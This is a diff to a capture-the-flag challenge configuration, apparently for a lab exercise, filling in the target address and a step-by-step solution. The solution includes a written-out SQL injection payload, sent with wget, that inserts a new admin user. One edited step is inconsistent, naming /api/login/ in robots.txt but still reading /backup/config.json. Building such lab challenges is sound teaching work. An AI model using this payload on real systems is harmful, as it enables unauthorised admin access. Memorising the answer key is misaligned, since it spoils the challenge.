@@ -7,7 +7,7 @@
   ],
   "challenge": {
     "id": "c1",
-    "vm_ip": "10.10.0.75", # TODO
+    "vm_ip": "10.10.0.101",
     "title": "Walking Experience",
     "difficulty": "intermediate",
     "target_minutes": 10,
@@ -16,24 +16,24 @@
     "solution_steps": [ # TODO
       {
         "action": "From the solver VM, run `nmap -sV -p- <c1-ip>` against the assigned challenge VM. Inspect the discovered HTTP service with `curl` or forward that port through your own VM to a browser on your computer.",
-        "evidence": "TCP 8127 serves the Discount Warehouse website. The public challenge description does not disclose this port.",
+        "evidence": "TCP 6546 serves the Walking Experience Website. The public challenge description does not disclose this port.",
         "hint": "Which service is listening on the target VM?"
       },
       {
         "action": "Enumerate the website with a browser or `curl`. Inspect `robots.txt`, follow its backup-directory entry and read the exposed configuration file. Use its test-account credentials to log in.",
-        "evidence": "`/robots.txt` identifies `/backup/`. The file `/backup/config.json` contains working test-account credentials.",
+        "evidence": "`/robots.txt` identifies `/api/login/`. The file `/backup/config.json` contains working test-account credentials.",
         "hint": "Which files did the site ask automated visitors to avoid?"
       },
       {
-        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user: `wget VM_IP:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
-        "evidence": "`wget VM_IP:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}'` returns a page with the flag on it.",
+        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user: `wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
+        "evidence": "`wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}'` returns a page with the flag on it.",
         "hint": "How does the returned data and return code change if you try different types of input in the username form?"
       }
     ],
     "deployment_instructions": "Use the files in `project/`: `compose.yml` defines the service and port mapping, `Dockerfile` builds the images, and `flag.txt` contains the challenge flag. From the project directory on the VM:
 
     `cp .env.example .env`
-    `sed -i 's|^ADMIN_SESSION_SECRET=.*|ADMIN_SESSION_SECRET=ARANDOMSTRING12345|' .env`
+    `sed -i 's|^ADMIN_SESSION_SECRET=.*|ADMIN_SESSION_SECRET=af96b127008ea86af123992730bfdc37267ce1d8d|' .env`
     `docker compose up -d --build`
 
     This creates the database and loads the initial routes automatically. The first build may take a few minutes. No database setup is needed.",
